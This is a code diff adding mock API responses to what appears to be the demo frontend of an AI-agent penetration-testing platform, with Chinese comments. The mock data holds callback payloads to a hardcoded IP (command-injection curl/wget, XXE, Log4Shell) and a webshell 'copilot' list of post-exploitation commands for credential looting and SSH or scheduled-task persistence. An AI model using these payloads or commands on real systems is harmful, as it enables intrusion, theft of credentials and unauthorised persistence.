@@ -1057,8 +1057,222 @@ export async function mockHandle<T>(method: string, rawPath: string, body?: Body
   return route(m, path, seg, q, b) as T;
 }
 
+// --- Agent 平台功能 mock 状态 ---
+const mockRescan: Record<string, { enabled: boolean; interval_min: number; last_run_ms: number }> = {};
+interface MockOob {
+  token: string;
+  created_at: number;
+  note?: string;
+  interactions: Record<string, unknown>[];
+  http_url: string;
+  payloads: Record<string, string>;
+}
+const mockOob: MockOob[] = [];
+function mockOobView(tok: string, note: string): MockOob {
+  const host = "216.108.231.193";
+  const base = "http://" + host + "/api/public/oob/" + tok;
+  return {
+    token: tok,
+    created_at: Date.now(),
+    note,
+    interactions: [],
+    http_url: base,
+    payloads: {
+      http_ssrf: base,
+      curl: "curl " + base + "/$(whoami)",
+      wget_dns: "wget http://" + host + "/api/public/oob/" + tok + "/`hostname`",
+      xxe: '<!ENTITY % x SYSTEM "' + base + '/xxe"> %x;',
+      log4shell_url: "${jndi:ldap://" + host + "/" + tok + "}",
+    },
+  };
+}
+function mockCopilot(os: string) {
+  if (os === "windows") {
+    return [
+      { stage: "recon", command: "whoami /all", why: "当前用户、组与权限", risk: "low" },
+      { stage: "recon", command: "systeminfo", why: "系统版本与补丁，匹配本地提权", risk: "low" },
+      { stage: "privesc", command: "whoami /priv", why: "查看 SeImpersonate 等可利用特权", risk: "low" },
+      { stage: "creds", command: "cmdkey /list", why: "已保存凭据，配合 runas /savecred", risk: "low" },
+      {
+        stage: "persist",
+        command: "schtasks /create /tn Updater /tr <payload> /sc onlogon",
+        why: "登录触发持久化",
+        risk: "high",
+      },
+    ];
+  }
+  return [
+    { stage: "recon", command: "id; uname -a; cat /etc/os-release", why: "当前身份与内核/发行版", risk: "low" },
+    { stage: "recon", command: "sudo -n -l 2>/dev/null", why: "免密 sudo 规则，常见提权入口", risk: "low" },
+    {
+      stage: "privesc",
+      command: "find / -perm -4000 -type f 2>/dev/null",
+      why: "SUID 文件，寻找可滥用二进制",
+      risk: "medium",
+    },
+    {
+      stage: "privesc",
+      command: "getcap -r / 2>/dev/null",
+      why: "文件 capabilities，cap_setuid 可提权",
+      risk: "medium",
+    },
+    {
+      stage: "creds",
+      command: "grep -RinE 'password|secret|api[_-]?key' /var/www 2>/dev/null | head",
+      why: "Web 目录硬编码凭据",
+      risk: "medium",
+    },
+    { stage: "loot", command: "cat /home/*/.aws/credentials 2>/dev/null", why: "云凭据搜集", risk: "medium" },
+    { stage: "persist", command: "echo '<key>' >> ~/.ssh/authorized_keys", why: "写公钥实现 SSH 持久化", risk: "high" },
+  ];
+}
+
 function route(m: string, path: string, seg: string[], q: URLSearchParams, b: Record<string, unknown>): unknown {
   const task = q.get("task") ?? undefined;
+
+  // ===== Agent 平台功能（#6/#7/#8/#10/#11/#14）demo 分支 =====
+  // #7 持续重扫
+  if (seg[0] === "tasks" && seg[2] === "rescan") {
+    const id = seg[1];
+    if (m === "PUT") {
+      const enabled = !!b.enabled;
+      const interval = typeof b.interval_min === "number" && b.interval_min >= 10 ? b.interval_min : 60;
+      mockRescan[id] = { enabled, interval_min: interval, last_run_ms: 0 };
+    }
+    const cur = mockRescan[id] ?? { enabled: false, interval_min: 60, last_run_ms: 0 };
+    return {
+      ...cur,
+      next_run_ms: cur.enabled ? (cur.last_run_ms || Date.now()) + cur.interval_min * 60000 : 0,
+    };
+  }
+  // #10 回放分叉
+  if (seg[0] === "tasks" && seg[2] === "fork" && m === "POST") {
+    const parent = seg[1];
+    const note = typeof b.note === "string" ? b.note : "";
+    return {
+      id: "t-fork-" + Math.random().toString(16).slice(2, 8),
+      name: "分叉 · #" + parent,
+      parent_id: parent,
+      seed: "由任务 #" + parent + " 分叉" + (note ? "：" + note : "") + "。换一条路径重新推进。",
+    };
+  }
+  // #11 多 Agent 协作
+  if (seg[0] === "tasks" && seg[2] === "orchestration" && m === "GET") {
+    return {
+      parent: { id: seg[1], name: "Acme 官网与后台外部渗透", status: "running", goal: "拿到 acme.com 后台管理权限" },
+      children: [
+        {
+          id: "t-sub-1",
+          name: "子任务 · 子域爆破与资产测绘",
+          status: "done",
+          goal: "枚举 acme.com 全量子域",
+          queued: false,
+          paused: false,
+        },
+        {
+          id: "t-sub-2",
+          name: "子任务 · API 越权深挖",
+          status: "running",
+          goal: "围绕 /v1/orders 做 BOLA 验证",
+          queued: false,
+          paused: false,
+        },
+        {
+          id: "t-sub-3",
+          name: "子任务 · 源码泄露利用",
+          status: "paused",
+          goal: "从 .git 泄露还原源码找二次漏洞",
+          queued: false,
+          paused: true,
+        },
+      ],
+      roles: [
+        {
+          key: "orchestrator",
+          name: "编排主控",
+          role: "orchestrator",
+          description: "拆解目标、派生子任务、汇总结论",
+          builtin: true,
+        },
+        { key: "recon", name: "侦察 Agent", role: "recon", description: "资产测绘与攻击面枚举", builtin: true },
+        { key: "exploit", name: "利用 Agent", role: "exploit", description: "漏洞验证与利用", builtin: true },
+        { key: "reporter", name: "报告 Agent", role: "reporter", description: "整理发现、生成交付报告", builtin: true },
+      ],
+    };
+  }
+  // #8 WebShell copilot
+  if (path === "/webshell/copilot" && m === "POST") {
+    const os = b.os === "windows" ? "windows" : "linux";
+    return { os, suggestions: mockCopilot(os) };
+  }
+  // #14 浏览器 Agent 驾驶舱
+  if (path === "/browser-agent/status" && m === "GET") {
+    return {
+      available: true,
+      enabled: true,
+      transport: "stdio",
+      tools: [
+        "browser_navigate",
+        "browser_click",
+        "browser_type",
+        "browser_snapshot",
+        "browser_screenshot",
+        "browser_evaluate",
+      ],
+      tool_count: 6,
+      health_error: "",
+      capture_on: true,
+      callback_host: "216.108.231.193",
+      health_checked_at: Date.now() - 60000,
+    };
+  }
+  // #6 OOB 带外监测
+  if (path === "/oob/register" && m === "POST") {
+    const tok = Math.random().toString(16).slice(2, 10);
+    const t = mockOobView(tok, typeof b.note === "string" ? b.note : "");
+    mockOob.unshift(t);
+    return t;
+  }
+  if (path === "/oob/tokens" && m === "GET") {
+    if (mockOob.length === 0) {
+      const demo = mockOobView("a1b2c3d4", "示例令牌");
+      demo.interactions = [
+        {
+          id: "i1",
+          token: "a1b2c3d4",
+          at: Date.now() - 120000,
+          proto: "http",
+          method: "GET",
+          path: "/api/public/oob/a1b2c3d4/root",
+          remote_ip: "203.0.113.9",
+          ua: "curl/8.4.0",
+          query: "",
+        },
+        {
+          id: "i2",
+          token: "a1b2c3d4",
+          at: Date.now() - 30000,
+          proto: "http",
+          method: "GET",
+          path: "/api/public/oob/a1b2c3d4/xxe",
+          remote_ip: "203.0.113.9",
+          ua: "Java/17",
+          query: "",
+        },
+      ];
+      mockOob.push(demo);
+    }
+    return { tokens: mockOob };
+  }
+  if (seg[0] === "oob" && seg[1] === "tokens" && seg[2]) {
+    const tok = seg[2];
+    if (m === "DELETE") {
+      const i = mockOob.findIndex((t) => t.token === tok);
+      if (i >= 0) mockOob.splice(i, 1);
+      return { ok: true };
+    }
+    return mockOob.find((t) => t.token === tok) ?? mockOobView(tok, "");
+  }
 
   // 攻击路径 / kill-chain（demo 静态示例）
   if (seg[0] === "tasks" && seg[2] === "attack-paths" && m === "GET") {
